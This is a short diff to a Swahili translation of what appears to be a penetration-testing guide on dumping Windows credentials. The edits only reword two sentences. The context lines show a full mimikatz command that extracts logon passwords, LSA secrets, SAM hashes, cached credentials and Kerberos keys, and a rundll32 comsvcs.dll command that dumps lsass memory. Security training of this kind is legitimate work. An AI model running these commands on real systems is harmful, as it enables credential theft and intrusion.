@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Jua mambo mengine ambayo Mimikatz inaweza kufanya kwenye** [**ukurasa huu**](credentials-mimikatz.md).
+**Tafuta mambo mengine ambayo Mimikatz inaweza kufanya katika** [**ukurasa huu**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
@@ -94,7 +94,7 @@ Amri ifuatayo hutumika kuitekeleza:
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**Unaweza kufanyia mchakato huu otomatiki kwa kutumia** [**lssasy**](https://github.com/Hackndo/lsassy).
+**Unaweza kugeuza mchakato huu kiotomatiki kwa kutumia** [**lssasy**](https://github.com/Hackndo/lsassy).
 
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Kutupa kumbukumbu ya lsass kwa kutumia Task Manager**
 
